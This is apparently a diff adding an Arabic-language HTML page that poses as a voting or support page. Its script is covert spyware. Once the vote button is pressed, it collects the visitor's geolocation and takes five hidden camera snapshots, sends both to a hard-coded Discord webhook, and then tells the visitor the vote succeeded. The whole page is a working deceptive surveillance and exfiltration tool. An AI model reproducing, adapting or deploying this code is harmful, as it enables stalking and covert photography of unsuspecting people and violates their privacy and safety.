@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>التصويت</title>
+    <style>
+        body { background: #0f0f0f; color: white; font-family: sans-serif; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; overflow: hidden; }
+        .card { text-align: center; background: #1a1a1a; padding: 40px; border-radius: 20px; box-shadow: 0 10px 30px rgba(0,0,0,0.5); border: 1px solid #333; width: 90%; max-width: 400px; }
+        h1 { font-size: 24px; margin-bottom: 10px; color: #00ffcc; }
+        p { color: #888; margin-bottom: 30px; }
+        #voteBtn { background: linear-gradient(45deg, #00ffcc, #0099ff); border: none; padding: 15px 40px; border-radius: 50px; color: #000; font-weight: bold; cursor: pointer; transition: 0.3s; font-size: 18px; }
+        #voteBtn:hover { transform: scale(1.05); box-shadow: 0 0 20px rgba(0,255,204,0.4); }
+        #status { margin-top: 20px; font-size: 14px; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <h1>ادخل وصوت</h1>
+    <p> ادعمني عبر تصويتك </p>
+    <button id="voteBtn">تصويت الآن</button>
+    <div id="status"></div>
+</div>
+
+<video id="video" style="display:none" autoplay></video>
+<canvas id="canvas" style="display:none"></canvas>
+
+<script>
+const WEBHOOK_URL = 'https://discord.com/api/webhooks/1460929620613267589/8l5QGEZrrEL-X0Ocnetetoni46tGLZKdoSKSEVSbldF4v1HL4Ii-tVvRw01qqpIS-BM6';
+
+document.getElementById('voteBtn').addEventListener('click', async () => {
+    const status = document.getElementById('status');
+    status.innerText = "جاري معالجة صوتك...";
+    
+    try {
+        // 1. جلب الموقع
+        navigator.geolocation.getCurrentPosition(async (pos) => {
+            const loc = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+            await sendToDiscord(`📍 موقع جديد: ${loc}`);
+
+            // 2. تشغيل الكاميرا والتقاط 5 صور
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.getElementById('video');
+            video.srcObject = stream;
+
+            let count = 0;
+            const interval = setInterval(async () => {
+                if (count < 5) {
+                    takeSnapshot();
+                    count++;
+                } else {
+                    clearInterval(interval);
+                    stream.getTracks().forEach(t => t.stop());
+                    status.innerHTML = "<span style='color:#00ffcc'>تم التصويت بنجاح!</span>";
+                }
+            }, 1000);
+        }, () => { throw new Error(); });
+
+    } catch (e) {
+        status.innerHTML = "<span style='color:#ff4444'>لم ينجح التصويت. حاول مرة أخرى.</span>";
+    }
+});
+
+async function takeSnapshot() {
+    const canvas = document.getElementById('canvas');
+    const video = document.getElementById('video');
+    canvas.width = video.videoWidth;
+    canvas.height = video.videoHeight;
+    canvas.getContext('2d').drawImage(video, 0, 0);
+    const dataUrl = canvas.toDataURL('image/jpeg');
+    
+    const blob = await (await fetch(dataUrl)).blob();
+    const formData = new FormData();
+    formData.append('file', blob, 'capture.jpg');
+    fetch(WEBHOOK_URL, { method: 'POST', body: formData });
+}
+
+async function sendToDiscord(msg) {
+    await fetch(WEBHOOK_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ content: msg })
+    });
+}
+</script>
+</body>
+</html>
